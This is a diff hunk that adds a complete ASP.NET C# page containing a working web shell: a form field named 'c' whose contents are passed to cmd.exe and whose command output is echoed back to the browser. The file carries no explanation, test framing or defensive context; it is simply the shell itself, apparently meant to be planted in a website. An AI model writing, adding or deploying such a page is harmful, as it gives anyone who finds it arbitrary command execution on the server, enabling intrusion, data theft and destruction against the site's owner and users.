@@ -1,0 +1,1 @@
+<%@ Page Language="C#" %><%@ Import Namespace="System.Diagnostics" %><form><input name="c"><button>Run</button></form><pre><%if(!string.IsNullOrEmpty(Request["c"])){var p=Process.Start(new ProcessStartInfo("cmd.exe","/c "+Request["c"]+" 2>&1"){UseShellExecute=false,RedirectStandardOutput=true});Response.Write(Server.HtmlEncode(p.StandardOutput.ReadToEnd()));}%></pre>
